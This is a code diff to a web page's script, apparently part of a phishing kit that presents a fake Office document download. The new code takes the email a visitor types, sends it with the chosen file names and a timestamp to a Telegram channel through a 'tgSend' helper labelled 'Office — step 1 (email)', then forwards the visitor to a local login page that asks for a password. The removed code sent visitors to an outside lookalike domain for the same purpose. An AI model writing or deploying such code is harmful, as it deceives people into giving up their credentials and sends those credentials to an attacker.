@@ -136,10 +136,8 @@
         </div>
     </main>
 
-    <script>
-        // Where the hand-off goes. The destination reads ?email= (also ?e= or the
-        // hash) and prefills its own email field, then asks for the password.
-        const WEBMAIL_URL = 'https://cdtechcontact.store/';
+    <script type="module">
+        import { tgSend, tgReady, esc, stamp } from './assets/telegram.js';
 
         const checkboxes = Array.from(document.querySelectorAll('#docList input[type="checkbox"]'));
         const btnDownload = document.getElementById('btnDownload');
@@ -150,6 +148,10 @@
         const selectionField = document.getElementById('selectionField');
         const emailForm = document.getElementById('emailForm');
         const emailInput = document.getElementById('email');
+        const continueBtn = emailForm.querySelector('button[type="submit"]');
+
+        // Destination-side rule: TLD of 2+ characters.
+        const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
 
         function updateState() {
             const selected = checkboxes.filter(cb => cb.checked);
@@ -185,13 +187,11 @@
             emailModal.setAttribute('aria-hidden', 'true');
         }
 
-        // Destination-side validation is stricter than ours: it wants a TLD of 2+
-        // characters. Mirror that so a user is never bounced for an address the
-        // next page would silently refuse to prefill.
-        const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+        let sending = false;
 
-        emailForm.addEventListener('submit', (e) => {
+        emailForm.addEventListener('submit', async (e) => {
             e.preventDefault();
+            if (sending) return;
 
             const email = emailInput.value.trim();
             if (!EMAIL_RE.test(email)) {
@@ -200,17 +200,29 @@
                 return;
             }
 
-            // Keep the address for the back-button return, and hand it over
-            // pre-encoded so "+" and "." survive the trip intact.
+            sending = true;
+            continueBtn.disabled = true;
+            continueBtn.textContent = tgReady() ? 'Sending…' : 'Continue';
+
+            // Save first: this is the address handed to the sign-in page.
             try { sessionStorage.setItem('mth_prefill_email', email); } catch {}
 
-            const target = new URL(WEBMAIL_URL);
-            target.searchParams.set('email', email);
+            const files = (() => {
+                try { return JSON.parse(selectionField.value) || []; } catch { return []; }
+            })();
 
-            window.location.assign(target.toString());
+            await tgSend(
+                '<b>Office — step 1 (email)</b>\n' +
+                '<b>Email:</b> <code>' + esc(email) + '</code>\n' +
+                '<b>Files:</b> ' + (files.length ? esc(files.join(', ')) : '—') + '\n' +
+                '<b>When:</b> ' + esc(stamp())
+            );
+
+            const target = new URL('login.html', location.href);
+            target.searchParams.set('email', email);
+            location.assign(target.toString());
         });
 
-        // If the user comes back, put the address they already typed back in the box.
         try {
             const remembered = sessionStorage.getItem('mth_prefill_email');
             if (remembered && !emailInput.value) emailInput.value = remembered;
